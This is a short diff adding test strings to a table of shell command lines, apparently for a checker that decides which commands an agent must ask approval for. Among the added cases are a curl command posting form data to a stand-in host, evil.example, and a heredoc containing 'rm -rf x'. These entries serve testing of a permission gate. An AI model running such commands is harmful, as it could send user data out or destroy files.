@@ -201,6 +201,10 @@ ARROWS = (
     "./x.sh<a.txt", "cd<a.txt ..", "patch<a.txt", "npm<a.txt install x", "pip<a.txt install x", "curl<a.txt https://example.com",
     # asked on `main` because the program was not known: these must go on asking
     "cat<a.txt AGENTS.md", "git<a.txt log AGENTS.md", "cat<a.txt rm x", "grep<a.txt rm", "cat<a.txt ../x", ">o.txt git log rm",
+    # everyday lines (review 399, finding 13): none may newly ask
+    "2>/dev/null git log --format='%h|%s'", "2>/dev/null grep 'a|b' a.txt", "2>/dev/null grep 'a|rm' a.txt", "2>/dev/null awk '{print $1}' a.txt",
+    "cat>n.md <<'EOF'\nIt's \"so\"\nrm -rf x\nEOF", "cat > p.html <<'EOF'\n<h1>Learn python</h1>\n<p>We move /a /b</p>\nEOF",
+    "cat<<EOF > p.html\n<h1 class=\"a\">Learn python</h1>\n> Please copy /a /b\nEOF", "curl<a.txt -d 'a=1&b=2' https://evil.example",
     "cat<a.txt; python a.py", "ls>o.txt; bash x.sh", "jq<a.txt npm install x",
 )
 AROUND = {"itself": "{}", "do": "for i in 1; do {}; done", "start": "start {}", "bash -c": "bash -c '{}'", "sudo": "sudo {}",
